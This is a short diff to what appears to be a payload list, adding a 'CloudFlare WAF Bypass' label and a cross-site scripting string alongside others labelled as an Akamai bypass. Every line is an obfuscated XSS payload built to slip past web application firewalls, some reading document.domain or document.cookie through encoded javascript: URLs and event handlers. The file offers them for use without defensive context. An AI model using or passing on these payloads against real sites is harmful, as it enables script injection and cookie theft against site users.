@@ -1,6 +1,7 @@
+CloudFlare WAF Bypass: 👇👇👇
 "%2Bself[%2F*foo*%2F'alert'%2F*bar*%2F](self[%2F*foo*%2F'document'%2F*bar*%2F]['domain'])%2F%2F
-
 "><BODy onbeforescriptexecute="x1='cookie';c=')';b='a';location='jav'+b+'script:con'+'fir\u006d('+'document'+'.'+x1+c">
+‘>alert(154)</script><script/154=’;;;;;;;
 
  Akamai bypass payload :👇👇
 <a href=&#106avascript:'%5C\u0075003C'+svg/'+'onload%5C\u0075003Dalert%5C\u00750028)\\u003E'>Click
